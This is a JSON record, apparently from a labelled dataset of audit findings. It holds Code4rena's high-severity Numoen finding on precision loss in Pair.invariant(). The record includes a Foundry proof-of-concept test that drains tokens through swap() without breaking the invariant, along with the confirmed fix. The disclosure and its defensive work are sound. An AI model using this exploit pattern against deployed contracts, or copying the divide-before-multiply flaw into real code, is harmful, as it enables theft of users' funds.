@@ -1,0 +1,99 @@
+{
+  "assignment": {
+    "category": "arithmetic",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "arithmetic.rounding_error"
+    ],
+    "subcategory": "rounding_error"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n[src/core/Pair.sol#L56](https://github.com/code-423n4/2023-01-numoen/blob/2ad9a73d793ea23a25a381faadc86ae0c8cb5913/src/core/Pair.sol#L56)<br>\n\nAn attacker can steal the funds without affecting the invariant.\n\n### Proof of Concept\n\nWe can say the function `Pair.invariant()` is the heart of the protocol.<br>\nAll the malicious trades should be prevented by this function.\n\n```solidity\nPair.sol\n52:   /// @inheritdoc IPair\n53:   function invariant(uint256 amount0, uint256 amount1, uint256 liquidity) public view override returns (bool) {\n54:     if (liquidity == 0) return (amount0 == 0 && amount1 == 0);\n55:\n56:     uint256 scale0 = FullMath.mulDiv(amount0, 1e18, liquidity) * token0Scale;//@audit-info precison loss\n57:     uint256 scale1 = FullMath.mulDiv(amount1, 1e18, liquidity) * token1Scale;//@audit-info precison loss\n58:\n59:     if (scale1 > 2 * upperBound) revert InvariantError();\n60:\n61:     uint256 a = scale0 * 1e18;\n62:     uint256 b = scale1 * upperBound;\n63:     uint256 c = (scale1 * scale1) / 4;\n64:     uint256 d = upperBound * upperBound;\n65:\n66:     return a + b >= c + d;\n67:   }\n\n```\n\nThe problem is there is a precision loss in the L56 and L57.<br>\nThe precision loss can result in the wrong invariant check result.<br>\nLet's say the `token0` has 6 decimals and liquidity has more than 24 decimals.<br>\nThen the first `FullMath.mulDiv` will cause significant rounding before it's converted to D18.<br>\nTo clarify the difference I wrote a custom function `invariant()` to see the actual value of `a+b-c-d`.\n\n      function invariant(uint256 amount0, uint256 amount1, uint256 liquidity, uint256 token0Scale, uint256 token1Scale) public view returns (uint256 res) {\n        if (liquidity == 0) {\n            require (amount0 == 0 && amount1 == 0);\n            return 0;\n        }\n\n        // uint256 scale0 = FullMath.mulDiv(amount0* token0Scale, 1e18, liquidity) ;\n        // uint256 scale1 = FullMath.mulDiv(amount1* token1Scale, 1e18, liquidity) ;\n        uint256 scale0 = FullMath.mulDiv(amount0, 1e18, liquidity) * token0Scale;\n        uint256 scale1 = FullMath.mulDiv(amount1, 1e18, liquidity) * token1Scale;\n\n        if (scale1 > 2 * upperBound) revert();\n\n        uint256 a = scale0 * 1e18;\n        uint256 b = scale1 * upperBound;\n        uint256 c = (scale1 * scale1) / 4;\n        uint256 d = upperBound * upperBound;\n\n        res = a + b - c - d;\n      }\n\n      function testAudit1() external\n      {\n        uint256 x = 1*10**6;\n        uint256 y = 2 * (5 * 10**24 - 10**21);\n        uint256 liquidity = 10**24;\n        uint256 token0Scale=10**12;\n        uint256 token1Scale=1;\n        emit log_named_decimal_uint(\"invariant\", invariant(x, y, liquidity, token0Scale, token1Scale), 36);\n\n        x = 1.5*10**6;\n        emit log_named_decimal_uint(\"invariant\", invariant(x, y, liquidity, token0Scale, token1Scale), 36);\n      }\n\nPut these two functions in the `LiquidityManagerTest.t.sol` and run the case.<br>\nThe result is as below and it shows that while the reserve0 amount changes to 150%, the actual value `a+b-c-d` does not change.\n\n    F:\\SOL\\Code\\Code4rena\\2023-01-numoen>forge test -vv --match-test testAudit1\n    [\u2812] Compiling...\n    No files changed, compilation skipped\n\n    Running 1 test for test/LiquidityManagerTest.t.sol:LiquidityManagerTest\n    [PASS] testAudit1() (gas: 10361)\n    Logs:\n      invariant: 0.000000000000000000000000000000000000\n      invariant: 0.000000000000000000000000000000000000\n\n    Test result: ok. 1 passed; 0 failed; finished in 5.74ms\n\nSo what does this mean? We know that if `a+b-c-d` is positive, it means anyone can call `swap()` to withdraw the excess value.<br>\nThe above test shows that the significant change in the token0 reserve amount did not change the value `a+b-c-d`.<br>\nBased on this, I wrote an attack case where dennis pulls 0.5&ast;10&ast;&ast;6 token0 without cost while the invariant stays at zero.<br>\nAlthough the benefit is only 0.5 USDC for this test case, this shows a possibility drawing value without affecting the invariant for pools with low decimals.\n\n```solidity\n  function testAttack() external\n  {\n    // token0 is USDC\n    token0Scale = 6;\n    token1Scale = 18;\n\n    // cuh adds liquidity\n    lendgine = Lendgine(factory.createLendgine(address(token0), address(token1), token0Scale, token1Scale, upperBound));\n\n    uint256 amount0 = 1.5*10**6;\n    uint256 amount1 = 2 * (5 * 10**24 - 10**21);\n    uint256 liquidity = 10**24;\n\n    token0.mint(cuh, amount0);\n    token1.mint(cuh, amount1);\n\n    vm.startPrank(cuh);\n    token0.approve(address(liquidityManager), amount0);\n    token1.approve(address(liquidityManager), amount1);\n\n    liquidityManager.addLiquidity(\n      LiquidityManager.AddLiquidityParams({\n        token0: address(token0),\n        token1: address(token1),\n        token0Exp: token0Scale,\n        token1Exp: token1Scale,\n        upperBound: upperBound,\n        liquidity: liquidity,\n        amount0Min: amount0,\n        amount1Min: amount1,\n        sizeMin: 0,\n        recipient: cuh,\n        deadline: block.timestamp\n      })\n    );\n    vm.stopPrank();\n    showLendgineInfo();\n\n    // dennis starts with zero token\n    assertEq(token0.balanceOf(dennis), 0);\n\n    // dennis pulls 0.5 USDC free\n    lendgine.swap(\n      dennis,\n      5*10**5,\n      0,\n      abi.encode(\n        SwapCallbackData({token0: address(token0), token1: address(token1), amount0: 0, amount1: 0, payer: dennis})\n      )\n    );\n\n    showLendgineInfo();\n\n    // assert\n    assertEq(token0.balanceOf(dennis), 5*10**5);\n  }\n```\n\n### Tools Used\n\nFoundry\n\n### Recommended Mitigation Steps\n\nMake sure to multiply first before division to prevent precision loss.\n\n```solidity\n  /// @inheritdoc IPair\n  function invariant(uint256 amount0, uint256 amount1, uint256 liquidity) public view override returns (bool) {\n    if (liquidity == 0) return (amount0 == 0 && amount1 == 0);\n\n    uint256 scale0 = FullMath.mulDiv(amount0 * token0Scale, 1e18, liquidity) ;//@audit-info change here\n    uint256 scale1 = FullMath.mulDiv(amount1 * token1Scale, 1e18, liquidity) ;//@audit-info change here\n\n    if (scale1 > 2 * upperBound) revert InvariantError();\n\n    uint256 a = scale0 * 1e18;\n    uint256 b = scale1 * upperBound;\n    uint256 c = (scale1 * scale1) / 4;\n    uint256 d = upperBound * upperBound;\n\n    return a + b >= c + d;\n  }\n\n```\n\n**[kyscott18 (Numoen) confirmed and commented](https://github.com/code-423n4/2023-01-numoen-findings/issues/264#issuecomment-1423005106):**\n > We agree with the issue and implemented the same fix.\n\n\n\n***\n \n",
+    "contest_id": "207",
+    "contest_link": "https://code4rena.com/contests/2023-01-numoen-contest",
+    "contest_prize_txt": "$60,500 USDC",
+    "finders_count": 1,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2023-01-numoen-findings/issues/264",
+    "id": "6510",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "hansfriese"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Precision Loss"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Rounding"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "50",
+    "protocol_name": "Numoen",
+    "protocols_protocol": {
+      "name": "Numoen",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquid Staking"
+          },
+          "score": 1
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 1
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Lending"
+          },
+          "score": 1
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Bridge"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 4.333333333333333,
+    "read": false,
+    "report_date": {},
+    "slug": "h-01-precision-loss-in-the-invariant-function-can-lead-to-loss-of-funds-code4rena-numoen-numoen-contest-git",
+    "source_link": "https://code4rena.com/reports/2023-01-numoen",
+    "sponsor_link": "https://twitter.com/numoen",
+    "sponsor_name": "Numoen",
+    "summary": "\nA bug report has been filed regarding a vulnerability in the code of the 'Pair.sol' file of the '2023-01-numoen' repository on GitHub. The vulnerability is related to the function 'Pair.invariant()', which is intended to prevent malicious trades. The bug is caused by a precision loss in lines 56 and 57, which can result in the wrong invariant check result.\n\nTo demonstrate the difference, a custom function 'invariant()' was written and tested. The test showed that while the reserve0 amount changed by 150%, the actual value 'a+b-c-d' did not change. This means that anyone can call 'swap()' to withdraw the excess value without affecting the invariant for pools with low decimals.\n\nTo mitigate the vulnerability, it is recommended to multiply first before division to prevent precision loss. This can be done by changing lines 56 and 57 of the 'Pair.sol' file.",
+    "title": "[H-01] Precision loss in the invariant function can lead to loss of funds"
+  }
+}
